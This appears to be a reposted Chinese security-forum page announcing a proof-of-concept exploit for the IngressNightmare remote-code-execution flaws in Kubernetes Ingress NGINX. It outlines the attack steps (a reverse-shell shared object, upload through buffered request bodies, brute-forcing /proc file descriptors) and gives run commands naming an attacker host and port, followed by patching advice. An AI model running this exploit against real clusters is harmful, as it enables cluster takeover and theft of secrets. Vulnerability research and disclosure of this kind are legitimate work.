@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Ingress NGINX - IngressNightmare 漏洞的 PoC 代码（CVE-2025-1097、CVE-2025-1098、CVE-2025-24514 和 CVE-2025-1974）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Ingress NGINX - IngressNightmare 漏洞的 PoC 代码（CVE-2025-1097、CVE-2025-1098、CVE-2025-24514 和 CVE-2025-1974）</h1>
+
+<div class="meta">
+
+作者：Anonymous
+
+<br>
+
+发布时间：2025-03-28 21:12:31
+
+<br>
+
+浏览：3812
+
+&nbsp;&nbsp;
+
+评论：6
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Ingress NGINX - IngressNightmare 漏洞的 PoC 代码（CVE-2025-1097、CVE-2025-1098、CVE-2025-24514 和 CVE-2025-1974）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2025-03-28 21:12:31</span>
+<span class="meta_comments"><a href="articles-73347.html#comments">6</a></span>
+                        <span class="meta_author"><a href="members-profile-888.html" title="Anonymous" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Anonymous</a></span>
+                        <span class="meta_eyes">3812</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>URL:<a href="https://github.com/hakaioffsec/IngressNightmare-PoC" target="_blank">https://github.com/hakaioffsec/IngressNightmare-PoC</a></p>
+<p>该项目针对 Kubernetes 的 Ingress NGINX Controller 中的关键未经身份验证的远程代码执行 (RCE)漏洞提供了攻击，统称为 IngressNightmare。（由Wiz研究）</p>
+<p>在最初的研究中，Wiz 团队没有提供 PoC 或功能漏洞，因此我们决定创建自己的并与社区分享。</p>
+<h2>概述</h2>
+<p>Ingress NGINX 控制器是 Kubernetes 环境中广泛使用的组件，用于管理对集群内服务的外部访问。最近在其准入控制器中发现的漏洞（CVE-2025-1097、CVE-2025-1098、CVE-2025-24514、CVE-2025-1974）可能导致跨命名空间的所有机密遭到未经授权的访问，并可能导致集群完全被接管。</p>
+<h2>漏洞利用工作流程</h2>
+<p>该漏洞主要遵循以下步骤：</p>
+<p>生成共享对象（由注入的ssl_engine属性使用）： 编译包含反向 shell payload 的 .so 库（evil_engine.so）。</p>
+<p>上传共享对象： 将编译后的共享对象发送到入口 pod，利用请求处理（客户端主体缓冲区）。这里的技巧是Content-Length向服务器发送不同的内容以保持连接打开并维护文件的文件描述符打开。</p>
+<p>暴力破解 fd： 遍历进程 ID 和文件描述符（/proc/{pid}/fd/{fd}）来识别引用上传对象的正确描述符。</p>
+<h2>用法</h2>
+<p>先决条件：Python 3.x GCC 编译器 Python 请求模块</p>
+<p>运行漏洞利用：</p>
+<p><code>pip3 install -r requirements.txt</code></p>
+<p><code>python3 exploit.py &lt;ingress_url&gt; &lt;admission_webhook_url&gt; [attacker_host:port](attacker_host:port)</code></p>
+<p>Exp使用：python3 xpl.py <a href="https://www.t00ls.com/" target="_blank">http://192.168.0.154</a> <a href="https://www.t00ls.com/" target="_blank">https://rke2-ingress-nginx-controller-admission.kube-system</a> 192.168.1.63:443 </p>
+<p>有时admission webhook位于不同的命名空间中。在这种情况下，您需要在末尾指定命名空间，例如kube-system、default或ingress-nginx。</p>
+<pre><code>&lt;ingress_url&gt;：目标 Ingress URL（公共）
+&lt;admission_webhook_url&gt;：准入 webhook URL（内部 webhook）
+Attacker_host:port：反向 shell 的主机和端口</code></pre>
+<h2>修复</h2>
+<p>立即更新：将 Ingress NGINX Controller 升级到修补版本（1.12.1 或 1.11.5）。</p>
+<p>限制准入 webhook：将对 webhook 的访问限制为仅限 Kubernetes API 服务器。</p>
+<p>暂时禁用：如果无法立即升级，请考虑暂时禁用准入控制器组件。</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="OSINT-articles.html">开源工具</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/08/88_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-888.html"><span>Anonymous</span></a><span class="posts">0篇文章</span><span class="posts">0篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">We are Anonymous!</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
